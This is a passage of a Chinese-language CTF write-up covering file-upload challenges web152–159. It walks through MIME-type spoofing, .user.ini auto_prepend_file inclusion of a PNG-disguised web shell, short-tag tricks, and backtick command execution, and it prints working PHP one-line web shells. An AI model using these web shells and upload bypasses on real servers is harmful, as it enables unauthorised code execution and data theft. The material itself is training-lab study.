src="https://image.3001.net/images/20240114/1705219977_65a39789b88577a65ad32.png" referrerpolicy="no-referrer" alt="image-20231101184224523"></a></p><p><span>直接修改前端源码之后，进行上传发现无法成功。</span></p><p><span>于是这里使用 BP 抓取上传的数据库，接着发到重发器进行测试：</span></p><p><span>先直接上传 PHP 后缀的文件，页面返回：</span></p><p><a href='https://image.3001.net/images/20240114/1705219975_65a39787ae6075946ceda.png'><img src="https://image.3001.net/images/20240114/1705219975_65a39787ae6075946ceda.png" referrerpolicy="no-referrer" alt="image-20231101184604776"></a></p><p><span>通过前端代码发现，这里只要是状态码不等于 0 的，则都是上传失败的数据包。</span></p><p><a href='https://image.3001.net/images/20240114/1705219972_65a397845ac522474db30.png'><img src="https://image.3001.net/images/20240114/1705219972_65a397845ac522474db30.png" referrerpolicy="no-referrer" alt="image-20231101184625324"></a></p><p><span>经过测试发现，这里进行了 MIME 检测，通过修改请求头中的 </span><code>Content-Type</code><span> 字段，将其修改为 </span><code>image/png</code><span> 即可实现任意文件上传。</span></p><p><a href='https://image.3001.net/images/20240114/1705219970_65a397823c571726ccadd.png'><img src="https://image.3001.net/images/20240114/1705219970_65a397823c571726ccadd.png" referrerpolicy="no-referrer" alt="image-20231101184857019"></a></p><blockquote><p><span>本关卡进行了 前端校验 + 后端的 MIME 值校验。</span></p><p><span>绕过方法：先上传一个后缀名为 png 的文件，接着使用 BP 抓取上传的数据包，将文件后缀 png 修改为 PHP，将 Content-Type 修改为 image/png 即可。</span></p></blockquote><p><a href='https://image.3001.net/images/20240114/1705219967_65a3977f3e3776bdf801a.png'><img src="https://image.3001.net/images/20240114/1705219967_65a3977f3e3776bdf801a.png" referrerpolicy="no-referrer" alt="image-20231101185032601"></a></p><p><a href='https://image.3001.net/images/20240114/1705219963_65a3977bdbd8aba0c0848.png'><img src="https://image.3001.net/images/20240114/1705219963_65a3977bdbd8aba0c0848.png" referrerpolicy="no-referrer" alt="image-20231101185355503"></a></p><h2 id='web153-前端--后端-mime--黑名单'><span>web153 前端 + 后端 MIME + 黑名单</span></h2><p><span>同样存在前端校验，这里我们上传一个 png 结尾的一句话木马文件，接着使用 BP 抓包进行测试。</span></p><p><span>经过测试发现，这里存在 </span><strong><span>前端校验 + 后端 MIME 校验 + 黑名单</span></strong><span>，发现可以通过修改请求头中的 </span><code>content-type</code><span> 值为 image/png，即可上传非脚本文件。</span></p><p><a href='https://image.3001.net/images/20240114/1705219960_65a397789a145fc65d683.png'><img src="https://image.3001.net/images/20240114/1705219960_65a397789a145fc65d683.png" referrerpolicy="no-referrer" alt="image-20231101190228068"></a></p><p><a href='https://image.3001.net/images/20240114/1705219958_65a3977644a2a443bab4b.png'><img src="https://image.3001.net/images/20240114/1705219958_65a3977644a2a443bab4b.png" referrerpolicy="no-referrer" alt="image-20231101190250111"></a></p><p><span>但是这里直接上传 php 后缀的文件是不行的，因此存在黑名单。</span></p><p><a href='https://image.3001.net/images/20240114/1705219956_65a397743d837bac1f1f3.png'><img src="https://image.3001.net/images/20240114/1705219956_65a397743d837bac1f1f3.png" referrerpolicy="no-referrer" alt="image-20231101190345149"></a></p><p><span>尝试替换为其他可以解析 PHP 代码的文件后缀，比如 </span><code>php3</code><span>、</span><code>php4</code><span>、</span><code>php</code><span>、</span><code>phtml</code><span>、</span><code>pht</code><span> 后缀。虽然都上传成功，但是都无法解析。访问直接下载该文件。因为其服务器使用的是 nginx 搭建，故而无法解析。</span></p><p><a href='https://image.3001.net/images/20240114/1705219953_65a397711b4e83ed4b564.png'><img src="https://image.3001.net/images/20240114/1705219953_65a397711b4e83ed4b564.png" referrerpolicy="no-referrer" alt="image-20231101190819687"></a></p><p><a href='https://image.3001.net/images/20240114/1705219950_65a3976e818539c807eee.png'><img src="https://image.3001.net/images/20240114/1705219950_65a3976e818539c807eee.png" referrerpolicy="no-referrer" alt="image-20231101190841994"></a></p><p><span>这里可以尝试上传</span><code>.htaccess</code><span> 文件，但是由于服务器是使用 nginx 搭建的，故而</span><code>.htaccess</code><span> 上传无效。但是可以上传</span><code>.user.ini</code><span> 文件。</span></p><p><code>.user.ini</code><span> 文件类似于 PHP 的 </span><code>php.ini</code><span> 文件，他们都可以称为是 PHP 的配置文件。</span><code>user.ini.</code><span> 它比 </span><code>.htaccess</code><span> 用的更广，不管是 nginx/apache/IIS，只要是以 </span><code>fastcgi</code><span> 运行的 </span><code>php</code><span> 都可以用这个方法。</span></p><p><span>使用</span><code>.user.ini</code><span> 的条件：</span></p><ul><li><p><span>服务器脚本语言为 PHP</span></p></li><li><p><span>对应目录下面有可执行的 php 文件，如 index.php</span></p></li><li><p><span>服务器使用 CGI/FastCGI 模式</span></p></li></ul><p><span>这里我们先上传 </span><code>zzz.png</code><span> 文件，内容为一句话木马：</span></p><p><a href='https://image.3001.net/images/20240114/1705219947_65a3976ba1a3f3cda6100.png'><img src="https://image.3001.net/images/20240114/1705219947_65a3976ba1a3f3cda6100.png" referrerpolicy="no-referrer" alt="image-20231101191828630"></a></p><p><span>接着我们上传 </span><code>.user.ini</code><span> 文件到服务器，文件的内容如下：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">ini</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">auto_prepend_file=zzz.png</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 46px;"></div><div class="CodeMirror-gutters" style="display: none; height: 46px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219944_65a397687d12b97f98f55.png'><img src="https://image.3001.net/images/20240114/1705219944_65a397687d12b97f98f55.png" referrerpolicy="no-referrer" alt="image-20231101192229052"></a></p><p><span>在 upload 目录下存在 index.php 文件，我们直接访问该文件利用即可（这里可能需要多刷新几次）。</span></p><p><a href='https://image.3001.net/images/20240114/1705219941_65a39765496a70c8e4580.png'><img src="https://image.3001.net/images/20240114/1705219941_65a39765496a70c8e4580.png" referrerpolicy="no-referrer" alt="image-20231101192308912"></a></p><p><strong><span>释义：</span></strong></p><p><span>在 PHP 的配置文件（php.ini） 中存在这么两个配置：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><span><span>​</span>x</span></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation" style=""><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">ini</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">; Automatically add files before PHP document.</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">; ；在PHP文档之前自动添加文件(类似于PHP语法中的include)</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">auto_prepend_file =</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"><span cm-text="" cm-zwsp="">
+</span></span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">; Automatically add files after PHP document.</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">; 在PHP文档之后自动添加文件(类似于PHP语法中的include)</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">auto_append_file =</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 184px;"></div><div class="CodeMirror-gutters" style="display: none; height: 184px;"></div></div></div></pre><p><span>而 </span><code>.user.ini</code><span> 文件官方对他的解析：</span></p><p><a href='https://image.3001.net/images/20240114/1705219938_65a3976288a4ecddd1917.png'><img src="https://image.3001.net/images/20240114/1705219938_65a3976288a4ecddd1917.png" referrerpolicy="no-referrer" alt="image-20231101192711220"></a></p><p><span>大概意思就是说，PHP 的 CGI/FastCGI 支持每个目录都有一个 PHP 配置文件，该配置文件就是 </span><code>.user.ini</code><span> 。</span></p><p><span>而我们上传的 </span><code>.user.ini</code><span> 内容为 </span><code>auto_prepend_file=zzz.png</code><span> 其实就是想让 zzz.png 上传之后的 upload 目录下的 index.php 文件包含 zzz.png 一句话木马文件，最终达到利用的效果。</span></p><p><strong><span>注意：</span><code>.user.ini</code><span> 配置文件的内容，只对当前目录有效！</span></strong></p><h2 id='web154-前端--后端-mime--黑名单--内容检查-php'><span>web154 前端 + 后端 MIME + 黑名单 + 内容检查 PHP</span></h2><p><span>经过测试，发现这里进行了 </span><strong><span>前端校验 + 后端 MIME + 文件内容检查 + 黑名单</span></strong></p><p><span>首先，我们上传文件后缀为 </span><code>png</code><span> ；</span><code>content-type</code><span> 值为 </span><code>image/png</code><span> 的图片，内容为一句话木马，提示如下：</span></p><p><a href='https://image.3001.net/images/20240114/1705219934_65a3975e237d0756d62f0.png'><img src="https://image.3001.net/images/20240114/1705219934_65a3975e237d0756d62f0.png" referrerpolicy="no-referrer" alt="image-20231101195608930"></a></p><p><span>由于后端返回的数据经过了 Unicode 编码，这里我们使用浏览器的控制台，使用 JS 中的 </span><code>alert()</code><span> 函数进行解码。</span></p><p><a href='https://image.3001.net/images/20240114/1705219931_65a3975b3867288b71094.png'><img src="https://image.3001.net/images/20240114/1705219931_65a3975b3867288b71094.png" referrerpolicy="no-referrer" alt="image-20231101195739086"></a></p><p><span>发现提示文件内容不合规，应该是对文件内容做了检查，优先猜测是 文件头检测，尝试加上 GIF89a 的文件头，发现问题依旧存在。</span></p><p><a href='https://image.3001.net/images/20240114/1705219929_65a397595bd790eb86bc0.png'><img src="https://image.3001.net/images/20240114/1705219929_65a397595bd790eb86bc0.png" referrerpolicy="no-referrer" alt="image-20231101195908349"></a></p><p><span>接着尝试制作图片马进行上传：</span></p><p><a href='https://image.3001.net/images/20240114/1705219924_65a3975486c74dc4a51f6.png'><img src="https://image.3001.net/images/20240114/1705219924_65a3975486c74dc4a51f6.png" referrerpolicy="no-referrer" alt="image-20231101200033851"></a></p><p><span>将该图片马上传：</span></p><p><a href='https://image.3001.net/images/20240114/1705219921_65a397516293d89da2a02.png'><img src="https://image.3001.net/images/20240114/1705219921_65a397516293d89da2a02.png" referrerpolicy="no-referrer" alt="image-20231101200259878"></a></p><p><span>发现依旧上传失败，尝试将最后木马去掉，加上一些其他字符。发现上传成功。</span></p><p><a href='https://image.3001.net/images/20240114/1705219907_65a39743d8c4f7f2aae02.png'><img src="https://image.3001.net/images/20240114/1705219907_65a39743d8c4f7f2aae02.png" referrerpolicy="no-referrer" alt="image-20231101200409601"></a></p><p><span>尝试把 </span><code>&lt;?php</code><span> 加上，发现上传失败：</span></p><p><a href='https://image.3001.net/images/20240114/1705219904_65a3974004f4002a54391.png'><img src="https://image.3001.net/images/20240114/1705219904_65a3974004f4002a54391.png" referrerpolicy="no-referrer" alt="image-20231101200509005"></a></p><p><span>发现问题的所在，这里不能带有 </span><code>&lt;?php</code><span> 字样，这里我们要说一下，如果服务器的 PHP 开启短标签或 asp 标签，我们可以不适用 </span><code>&lt;?php</code><span> 即可解析 PHP 代码。</span></p><p><span>这里我们说以下两种方法：</span></p><p><span>在 PHP7 以下版本中，可以使用如下方法解析 PHP 代码：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">php</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">&lt;script language="php"&gt;phpinfo();&lt;/script&gt;</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 46px;"></div><div class="CodeMirror-gutters" style="display: none; height: 46px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219899_65a3973b7c5b0eb635867.png'><img src="https://image.3001.net/images/20240114/1705219899_65a3973b7c5b0eb635867.png" referrerpolicy="no-referrer" alt="image-20231101223728646"></a></p><p><span>在 PHP 全版本中使用如下方法也可以解析 PHP 代码：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">php</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">&lt;?=phpinfo();?&gt;</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 46px;"></div><div class="CodeMirror-gutters" style="display: none; height: 46px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219896_65a397389d466c342d5ae.png'><img src="https://image.3001.net/images/20240114/1705219896_65a397389d466c342d5ae.png" referrerpolicy="no-referrer" alt="image-20231101223832204"></a></p><p><span>通过服务器响应内容发现，这里是 PHP7 版本的，因此不能使用第一种方法，我们可以使用第二种方法绕过。</span></p><p><span>这里经过测试，发现可以上传任意后缀的文件，但是无法上传 PHP 后缀的文件，于是这里我们上一题的方法</span><code>.user.ini</code><span> 文件。</span></p><p><span>先上传后缀为 png 的一句话木马文件：</span></p><p><a href='https://image.3001.net/images/20240114/1705219894_65a3973661c3cee3c06cb.png'><img src="https://image.3001.net/images/20240114/1705219894_65a3973661c3cee3c06cb.png" referrerpolicy="no-referrer" alt="image-20231101224440104"></a></p><p><span>其次再上传 </span><code>.user.ini</code><span> 文件：</span></p><p><a href='https://image.3001.net/images/20240114/1705219891_65a39733c053c930c3873.png'><img src="https://image.3001.net/images/20240114/1705219891_65a39733c053c930c3873.png" referrerpolicy="no-referrer" alt="image-20231101224539204"></a></p><p><span>访问与</span><code>.user.ini</code><span> 同目录下的 index.php 文件，则自动包含图片马文件：</span></p><p><a href='https://image.3001.net/images/20240114/1705219890_65a397324bb5152738b35.png'><img src="https://image.3001.net/images/20240114/1705219890_65a397324bb5152738b35.png" referrerpolicy="no-referrer" alt="image-20231101224706801"></a></p><h2 id='web155-前端--后端-mime--黑名单--内容检查-php'><span>web155 前端 + 后端 MIME + 黑名单 + 内容检查 php</span></h2><p><span>经过测试，本道题跟上一关方法一致，都是基于 </span><strong><span>前端 + 后端 MIME + 黑名单 + 内容检查 PHP</span></strong></p><p><span>先上传 </span><code>.user.ini</code><span> 文件，文件内容如下：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">ini</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">auto_prepend_file=x1ong.png</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 46px;"></div><div class="CodeMirror-gutters" style="display: none; height: 46px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219887_65a3972f56a9637b5a3b4.png'><img src="https://image.3001.net/images/20240114/1705219887_65a3972f56a9637b5a3b4.png" referrerpolicy="no-referrer" alt="image-20231102100654913"></a></p><p><span>其次上传 </span><code>x1ong.png</code><span> 文件，内容如下：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">php</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">&lt;?=@eval($_REQUEST["cmd"]);?&gt;</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 46px;"></div><div class="CodeMirror-gutters" style="display: none; height: 46px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219884_65a3972c6fee25a1f7e47.png'><img src="https://image.3001.net/images/20240114/1705219884_65a3972c6fee25a1f7e47.png" referrerpolicy="no-referrer" alt="image-20231102101028861"></a></p><p><span>最后利用即可：</span></p><p><a href='https://image.3001.net/images/20240114/1705219882_65a3972a4835f343f140e.png'><img src="https://image.3001.net/images/20240114/1705219882_65a3972a4835f343f140e.png" referrerpolicy="no-referrer" alt="image-20231102101739553"></a></p><p><span>其实这里也是支持短标签解析的。</span></p><h2 id='web156-前端--后端-mime--黑名单--内容检查-php'><span>web156 前端 + 后端 MIME + 黑名单 + 内容检查 php/[]</span></h2><p><span>本关和上关多过滤了 左右中括号，致使我们不能使用如下方法：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">php</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">&lt;?=eval($_REQUEST['cmd']);?&gt;</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 46px;"></div><div class="CodeMirror-gutters" style="display: none; height: 46px;"></div></div></div></pre><p><span>但是，我们可以使用 </span><code>{}</code><span> 代替 </span><code>[]</code><span>，可以达到一样的效果。</span></p><p><a href='https://image.3001.net/images/20240114/1705219878_65a39726efe20d68ec034.png'><img src="https://image.3001.net/images/20240114/1705219878_65a39726efe20d68ec034.png" referrerpolicy="no-referrer" alt="image-20231102102630935"></a></p><p><a href='https://image.3001.net/images/20240114/1705219876_65a39724b13bfe69cba8d.png'><img src="https://image.3001.net/images/20240114/1705219876_65a39724b13bfe69cba8d.png" referrerpolicy="no-referrer" alt="image-20231102102420436"></a></p><p><span>这里同样上传 </span><code>.user.ini</code><span> 配置文件。</span></p><p><a href='https://image.3001.net/images/20240114/1705219874_65a39722e4f879e16defc.png'><img src="https://image.3001.net/images/20240114/1705219874_65a39722e4f879e16defc.png" referrerpolicy="no-referrer" alt="image-20231102102810651"></a></p><h2 id='web157-158-反引号执行命令'><span>web157-158 反引号执行命令</span></h2><p><span>经过测试，本关比上一关多过滤了 </span><code>{</code><span>、命令执行函数：</span><code>system</code><span>、</span><code>passthru</code><span>、</span><code>shell_exec</code><span>、</span><code>exec</code><span> 等，同时过滤了 </span><code>echo</code><span> 等关键字。</span></p><p><span>但是放出了反引号，在 PHP 中，我们也可以使用反引号达到命令执行的效果，如下：</span></p><p><a href='https://image.3001.net/images/20240114/1705219872_65a39720797ecd0869013.png'><img src="https://image.3001.net/images/20240114/1705219872_65a39720797ecd0869013.png" referrerpolicy="no-referrer" alt="image-20231102104155610"></a></p><p><span>但是这里由于过滤了 </span><code>echo</code><span> 关键字，没有 </span><code>echo</code><span> 关键字，以上方法是行不通的。</span></p><p><span>不过在 PHP 表达式写法中，可以不使用 </span><code>echo</code><span> 关键字，即可使用反引号达到命令执行的效果，如下：</span></p><p><a href='https://image.3001.net/images/20240114/1705219870_65a3971ed64a11f297a93.png'><img src="https://image.3001.net/images/20240114/1705219870_65a3971ed64a11f297a93.png" referrerpolicy="no-referrer" alt="image-20231102104536424"></a></p><p><span>因此，我们这里依旧上传 </span><code>.user.ini</code><span> 包含 </span><code>x1ong.png</code><span> 文件，内容如下：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">php</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">&lt;?=`tac /var/www/html/flag.*`?&gt;</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 46px;"></div><div class="CodeMirror-gutters" style="display: none; height: 46px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219852_65a3970c06f7bf0b5591e.png'><img src="https://image.3001.net/images/20240114/1705219852_65a3970c06f7bf0b5591e.png" referrerpolicy="no-referrer" alt="image-20231102103635313"></a></p><p><a href='https://image.3001.net/images/20240114/1705219849_65a3970908ce70e291e49.png'><img src="https://image.3001.net/images/20240114/1705219849_65a3970908ce70e291e49.png" referrerpolicy="no-referrer" alt="image-20231102104708880"></a></p><h2 id='web159-反引号执行命令'><span>web159 反引号执行命令</span></h2><p><span>这里同上一样，都是先上传</span><code>.user.ini</code><span> 引入 </span><code>x1ong.png</code><span> 文件。</span></p><p><code>x1ong.png</code><span> 文件内容如下：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" 